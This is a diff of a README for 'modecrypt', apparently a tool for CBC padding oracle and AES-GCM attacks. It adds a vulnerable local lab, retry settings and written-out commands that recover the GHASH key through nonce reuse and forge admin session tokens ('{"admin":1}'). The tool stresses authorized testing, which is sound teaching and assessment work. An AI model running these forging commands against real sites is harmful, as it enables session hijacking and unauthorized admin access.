@@ -234,10 +234,13 @@ Prefer a browser? The local web console shows live progress and results:
 ./run_web.sh
 ```
 
-It opens `http://127.0.0.1:8000/`, runs only on your machine, and writes the same
-`cbc-attack-report.json`. The target fields are editable in the page, so you can
-test your own authorized website without editing `oracle.json` — that file only
-provides the starting defaults.
+It opens `http://127.0.0.1:8000/` at the mode homepage, runs only on your
+machine, and writes the same `cbc-attack-report.json`. The homepage shows four
+encryption-mode cards (CBC is available; GCM, ECB, and CFB are coming soon).
+Click **Open CBC** to enter the console; **Back to Home** returns to the
+homepage. The target fields are editable in the page, so you can test your own
+authorized website without editing `oracle.json` — that file only provides the
+starting defaults.
 
 Run only one stage if you prefer:
 
@@ -262,13 +265,23 @@ the application accepts and rejects a token:
   "token_encoding": "base64",
   "accepted_status": [200],
   "rejected_markers": ["invalid padding", "decryption failed"],
-  "delay": 0.1
+  "delay": 0.1,
+  "timeout": 10,
+  "retries": 2,
+  "retry_backoff": 0.5
 }
 ```
 
 `token_location` supports `header`, `cookie`, `query`, `json`, and `body`.
 `body` requires a `body_template` containing the `{token}` placeholder.
 `token_encoding` supports `base64`, `base64url`, `hex`, and `raw`.
+
+`timeout` is the per-request wait in seconds, `delay` pauses between guesses,
+and `retries` / `retry_backoff` retry transient timeouts and connection errors
+with a linearly increasing pause. A request that still fails is reported as an
+error rather than treated as a padding verdict. Both the CLI and the web page
+let you adjust these settings; lower `--workers` (or **Workers**) if the target
+is slow or overloaded.
 
 Copy a session token from a request you made as a regular user, then probe the
 endpoint before attempting decryption:
@@ -294,7 +307,7 @@ session token for this step — only the confirmed oracle.
 ```bash
 modecrypt cbc forge oracle.json \
   --payload '{"admin":1}' \
-  --workers 16 \
+  --workers 8 \
   --verify-url https://app.example.com/dashboard \
   --cookie-name session \
   --verify-marker "Admin Vault" \
@@ -367,6 +380,60 @@ Only test applications you own or have explicit written permission to assess.
 `HttpPaddingOracle` refuses to send any request unless `authorized=True` is
 passed.
 
+### GCM attack core (authorized targets only)
+
+GCM is authenticated encryption, so the CBC padding oracle does not apply. The
+realistic failures are **broken tag verification** and **nonce reuse**. The GCM
+module demonstrates both, including the **Forbidden Attack**, which recovers
+the GHASH key `H` from two messages that share a nonce and then forges a valid
+tag without knowing the AES key.
+
+A deliberately vulnerable local lab is included so the attacks can be shown
+safely:
+
+```bash
+./run_gcm_lab.sh          # serves http://127.0.0.1:8070/
+```
+
+The lab reuses one nonce for every encryption and only compares the first two
+bytes of the authentication tag. In the web console (`./run_web.sh`), open the
+**GCM** card at `http://127.0.0.1:8000/gcm`.
+
+Command-line examples against the lab (`gcm-oracle.json` already points at it):
+
+```bash
+export PYTHONPATH=src
+
+# Collect two samples that share a nonce.
+python3 -m modecrypt.main gcm sample gcm-oracle.json \
+  --msg 'user=guest;role' --msg 'user=admin;role' --authorized > samples.json
+
+# Is the tag actually verified?
+python3 -m modecrypt.main gcm auth gcm-oracle.json --samples samples.json --authorized
+
+# Nonce reuse and plaintext recovery.
+python3 -m modecrypt.main gcm nonce-reuse gcm-oracle.json --samples samples.json \
+  --known-index 0 --known-plaintext 'user=guest;role' --authorized
+
+# Forbidden Attack: recover H, forge a tag, verify the admin page.
+python3 -m modecrypt.main gcm forge gcm-oracle.json --samples samples.json \
+  --known-index 0 --known-plaintext 'user=guest;role' \
+  --payload '{"admin":1}' \
+  --verify-url http://127.0.0.1:8070/gcm/dashboard \
+  --authorized
+```
+
+Each command prints the same report fields as CBC (`Website`, `Item`, `Mode`,
+`Objective`, `Evidence`, `Outcome`) and can write a JSON report with
+`--report`.
+
+For a beginner walkthrough, see [HOW_TO_USE_GCM.md](HOW_TO_USE_GCM.md).
+
+The current Forbidden Attack implementation supports one-block ciphertexts
+(up to 16 bytes) with identical AAD, which is enough for a clear demonstration.
+The GCM primitives are pure Python and are validated against NIST test vectors
+in `tests/test_gcm_crypto.py`.
+
 ### Run tests
 
 ```bash
@@ -421,7 +488,7 @@ git checkout -b feature/cbc-padding-oracle
 - [x] Establish the project architecture.
 - [ ] Develop the Cryptanalysis Engine.
 - [x] Implement the CBC attack module.
-- [ ] Implement the GCM attack modules.
+- [x] Implement the GCM attack modules.
 - [ ] Implement the CTR attack module.
 - [ ] Implement the ECB attack module.
 - [ ] Implement the CFB attack module.
